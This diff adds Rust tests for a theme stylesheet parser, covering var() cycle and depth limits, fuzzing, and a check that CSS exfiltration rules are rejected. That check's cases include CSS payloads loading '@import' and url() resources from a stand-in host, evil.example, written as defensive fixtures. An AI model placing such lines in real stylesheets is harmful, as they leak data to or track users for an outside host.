@@ -563,3 +563,91 @@ fn theme_stylesheet_plugin_view_id_does_not_pollute_selector_attributes() {
     );
     assert!(!theme.selector_attributes().contains("id"));
 }
+
+#[rstest::rstest]
+#[case::direct_self_cycle(vec![("--a", "var(--a)")], "var(--a)", None)]
+#[case::mutual_cycle(vec![("--a", "var(--b)"), ("--b", "var(--a)")], "var(--a)", None)]
+#[case::three_way_cycle(vec![("--a", "var(--b)"), ("--b", "var(--c)"), ("--c", "var(--a)")], "var(--a)", None)]
+fn var_substitution_rejects_cycles(
+    #[case] defs: Vec<(&str, &str)>,
+    #[case] expr: &str,
+    #[case] expected: Option<&str>,
+) {
+    let vars: HashMap<String, String> = defs
+        .into_iter()
+        .map(|(k, v)| (k.to_owned(), v.to_owned()))
+        .collect();
+    let mut budget = Budget::new();
+    assert_eq!(substitute(expr, &vars, &mut budget).as_deref(), expected);
+}
+
+#[rstest::rstest]
+#[case::depth_15_below_limit(15, true)]
+#[case::depth_16_at_limit(16, true)]
+#[case::depth_17_above_limit(17, false)]
+fn var_substitution_depth_bva(#[case] chain_len: usize, #[case] should_resolve: bool) {
+    let mut vars = HashMap::new();
+    for i in 0..chain_len {
+        let next = if i + 1 == chain_len {
+            "#112233".to_owned()
+        } else {
+            format!("var(--v{})", i + 1)
+        };
+        vars.insert(format!("--v{i}"), next);
+    }
+    let mut budget = Budget::new();
+    let resolved = substitute("var(--v0)", &vars, &mut budget);
+    if should_resolve {
+        assert_eq!(resolved.as_deref(), Some("#112233"));
+    } else {
+        assert_eq!(resolved, None);
+    }
+}
+
+#[rstest::rstest]
+#[case::at_import("@import url('https://evil.example/leak.css');\nwindow { color: #112233; }")]
+#[case::background_url("window { background: url(https://evil.example/pixel.png); }")]
+#[case::multiline_comment_and_url(
+    "/* multi\nline\ncomment */\nwindow {\n  background: url('https://evil.example/x');\n  color: #334455;\n}"
+)]
+fn css_exfiltration_rules_are_rejected_and_multiline_blocks_parse(#[case] css: &str) {
+    let sheet = Stylesheet::parse(css, &Vocabulary::version(1));
+    assert!(
+        !sheet.report().issues.is_empty(),
+        "expected @import or url() to be reported as an issue for: {css}"
+    );
+}
+
+proptest::proptest! {
+    #![proptest_config(proptest::prelude::ProptestConfig::with_cases(64))]
+
+    #[test]
+    fn theme_stylesheet_and_values_never_panic_multiline(
+        css in "(?s).{0,512}",
+        plugin in "[a-z0-9_-]{1,24}",
+        val in "(?s).{0,64}",
+        prop_idx in 0usize..50,
+    ) {
+        use crate::shared::theme_values::{Property, parse_color, parse_value};
+        const ALL_PROPERTIES: &[Property] = &[
+            Property::Background, Property::Color, Property::FontFamily, Property::FontSize,
+            Property::FontWeight, Property::FontStyle, Property::LineHeight, Property::TextDecoration,
+            Property::TextAlign, Property::WhiteSpace, Property::TextOverflow, Property::LineClamp,
+            Property::Border, Property::BorderWidth, Property::BorderColor, Property::BorderStyle,
+            Property::BorderRadius, Property::BoxShadow, Property::Padding, Property::Margin,
+            Property::Gap, Property::RowGap, Property::ColumnGap, Property::Opacity,
+            Property::Display, Property::Visibility, Property::Overflow, Property::OverflowX,
+            Property::OverflowY, Property::Position, Property::Inset, Property::Width,
+            Property::Height, Property::MinWidth, Property::MinHeight, Property::MaxWidth,
+            Property::MaxHeight, Property::AspectRatio, Property::FlexDirection, Property::FlexWrap,
+            Property::FlexGrow, Property::FlexShrink, Property::FlexBasis, Property::Flex,
+            Property::AlignItems, Property::AlignSelf, Property::AlignContent, Property::JustifyContent,
+            Property::Cursor, Property::ListStyleType,
+        ];
+        let vocab = Vocabulary::version(1);
+        let _ = Stylesheet::parse(&css, &vocab);
+        let _ = Stylesheet::parse_for_plugin(&css, &vocab, &plugin);
+        let _ = parse_color(&val);
+        let _ = parse_value(ALL_PROPERTIES[prop_idx % ALL_PROPERTIES.len()], &val);
+    }
+}
